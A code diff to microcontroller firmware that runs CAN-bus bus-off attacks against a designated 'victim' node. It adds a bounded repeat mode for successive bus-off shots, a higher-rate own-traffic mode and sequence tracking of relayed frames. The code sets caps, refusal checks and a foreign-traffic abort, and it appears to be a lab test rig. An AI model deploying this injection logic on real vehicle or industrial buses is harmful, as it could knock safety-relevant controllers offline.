@@ -39,6 +39,11 @@ static constexpr uint32_t MAX_PULSES = 48;
 static constexpr uint32_t MAX_RUN_US = 150000;
 static constexpr uint32_t SILENCE_US = 40000;
 static constexpr uint32_t LISTEN_MS = 5000;
+// Repeat mode: every shot passes the same refusal checks as a single one.
+static constexpr uint32_t MAX_SHOTS = 60, MIN_SHOT_PERIOD_MS = 1000, MAX_REPEAT_S = 60;
+// Own numbered traffic: 100 ms by default, faster only for a bounded time.
+static constexpr uint32_t OWN_PERIOD_MS = 100, MIN_OWN_PERIOD_MS = 10, MAX_LOAD_S = 90;
+static constexpr uint32_t NO_ID = UINT32_MAX;
 
 inline uint32_t get_seq(const uint8_t *d) { return ((uint32_t) d[0] << 16) | ((uint32_t) d[1] << 8) | d[2]; }
 
@@ -99,22 +104,29 @@ struct Console {
   }
 };
 
-/// One command gives one bounded run. Nothing stays armed between runs or after boot.
+/// Commands: "BUSOFF <pulses>" gives one run, "REPEAT <pulses> <period_ms> <seconds>" a bounded
+/// series, "LOAD <period_ms> <seconds>" faster own traffic. Nothing is armed at boot.
 class Injector {
  public:
-  void configure(gpio_num_t tx, gpio_num_t rx, uint32_t victim_id, uint32_t own_id) {
+  /// relay_id: numbered frames of the other segment that the victim may forward to this one.
+  void configure(gpio_num_t tx, gpio_num_t rx, uint32_t victim_id, uint32_t own_id, uint32_t relay_id = NO_ID) {
     tx_ = tx;
     rx_ = rx;
     victim_id_ = victim_id;
     own_id_ = own_id;
+    relay_id_ = relay_id;
   }
 
-  SeqCheck victim;
+  SeqCheck victim, relay;
   uint32_t foreign{0};
 
   void on_frame(uint32_t can_id, bool extended, bool rtr, uint8_t dlc, const uint8_t *data) {
     if (can_id == victim_id_ && !extended && !rtr && dlc == 8) {
       victim.feed("witness", get_seq(data));
+      return;
+    }
+    if (can_id == relay_id_ && !extended && !rtr && dlc == 8) {
+      relay.feed("relay", get_seq(data));
       return;
     }
     if (foreign++ == 0)
@@ -132,6 +144,7 @@ class Injector {
     }
     if (console_.poll())
       this->command_(now);
+    this->repeat_(now);
     if (pending_ != 0 && now - pending_ms_ >= 50) {  // own frames are off the wire by now
       const uint32_t pulses = pending_;
       pending_ = 0;
@@ -143,7 +156,11 @@ class Injector {
       }
     }
     // Own traffic: only after the listen phase and only while the victim is there to acknowledge.
-    if (pending_ == 0 && now - sent_ms_ >= 100 && this->refusal_(now) == nullptr) {
+    if (own_period_ms_ != OWN_PERIOD_MS && now - load_start_ms_ >= load_ms_) {
+      own_period_ms_ = OWN_PERIOD_MS;
+      ESP_LOGI("busoff", "BO LOAD done tx=%u", (unsigned) tx_seq_);
+    }
+    if (pending_ == 0 && now - sent_ms_ >= own_period_ms_ && this->refusal_(now) == nullptr) {
       sent_ms_ = now;
       if (send_seq(port, own_id_, tx_seq_)) {
         tx_seq_++;
@@ -160,16 +177,59 @@ class Injector {
              (unsigned) esphome::millis(), (unsigned) victim.n, (unsigned) victim.last, (unsigned) victim.missing,
              (unsigned) victim.dup, (unsigned) victim.back, (unsigned) foreign, (unsigned) tx_seq_,
              (unsigned) tx_refused_, tec, rec);
+    if (relay_id_ != NO_ID)
+      ESP_LOGI("busoff", "BO relay t=%u n=%u last=%u miss=%u dup=%u back=%u", (unsigned) esphome::millis(),
+               (unsigned) relay.n, (unsigned) relay.last, (unsigned) relay.missing, (unsigned) relay.dup,
+               (unsigned) relay.back);
   }
 
  protected:
   void command_(uint32_t now) {
-    unsigned pulses = 0;
-    if (sscanf(console_.line, "BUSOFF %u", &pulses) != 1 || pulses == 0 || pulses > MAX_PULSES) {
-      ESP_LOGW("busoff", "BO REFUSED command");
+    unsigned pulses = 0, period = 0, seconds = 0;
+    if (sscanf(console_.line, "LOAD %u %u", &period, &seconds) == 2 && period >= MIN_OWN_PERIOD_MS &&
+        period < OWN_PERIOD_MS && seconds != 0 && seconds <= MAX_LOAD_S) {
+      own_period_ms_ = period;
+      load_start_ms_ = now;
+      load_ms_ = seconds * 1000;
+      ESP_LOGI("busoff", "BO LOAD period_ms=%u s=%u tx=%u", period, seconds, (unsigned) tx_seq_);
       return;
     }
-    pending_ = pulses;
+    if (pending_ == 0 && repeat_ms_ == 0) {
+      if (sscanf(console_.line, "BUSOFF %u", &pulses) == 1 && pulses != 0 && pulses <= MAX_PULSES) {
+        pending_ = pulses;
+        pending_ms_ = now;
+        return;
+      }
+      if (sscanf(console_.line, "REPEAT %u %u %u", &pulses, &period, &seconds) == 3 && pulses != 0 &&
+          pulses <= MAX_PULSES && period >= MIN_SHOT_PERIOD_MS && period <= 60000 && seconds != 0 &&
+          seconds <= MAX_REPEAT_S) {
+        repeat_pulses_ = pulses;
+        repeat_period_ms_ = period;
+        repeat_start_ms_ = now;
+        repeat_ms_ = seconds * 1000;
+        repeat_shots_ = 0;
+        ESP_LOGI("busoff", "BO REPEAT start t=%u s=%u", (unsigned) now, seconds);
+        return;
+      }
+    }
+    ESP_LOGW("busoff", "BO REFUSED command");
+  }
+
+  /// A shot waits until the victim is back on the bus, so its recovery backoff sets the real rate.
+  void repeat_(uint32_t now) {
+    if (repeat_ms_ == 0 || pending_ != 0)
+      return;
+    if (foreign != 0 || repeat_shots_ >= MAX_SHOTS || now - repeat_start_ms_ >= repeat_ms_) {
+      ESP_LOGI("busoff", "BO REPEAT done t=%u shots=%u foreign=%u", (unsigned) now, (unsigned) repeat_shots_,
+               (unsigned) foreign);
+      repeat_ms_ = 0;
+      return;
+    }
+    if ((repeat_shots_ != 0 && now - repeat_shot_ms_ < repeat_period_ms_) || this->refusal_(now) != nullptr)
+      return;
+    repeat_shots_++;
+    repeat_shot_ms_ = now;
+    pending_ = repeat_pulses_;
     pending_ms_ = now;
   }
 
@@ -244,7 +304,10 @@ class Injector {
   }
 
   gpio_num_t tx_{GPIO_NUM_NC}, rx_{GPIO_NUM_NC};
-  uint32_t victim_id_{0}, own_id_{0};
+  uint32_t victim_id_{NO_ID}, own_id_{0}, relay_id_{NO_ID};
+  uint32_t repeat_pulses_{0}, repeat_period_ms_{0}, repeat_start_ms_{0}, repeat_ms_{0}, repeat_shots_{0},
+      repeat_shot_ms_{0};
+  uint32_t own_period_ms_{OWN_PERIOD_MS}, load_start_ms_{0}, load_ms_{0};
   Console console_;
   bool listening_{false};
   uint32_t listen_start_ms_{0}, pending_{0}, pending_ms_{0}, sent_ms_{0}, tx_seq_{0}, tx_refused_{0};
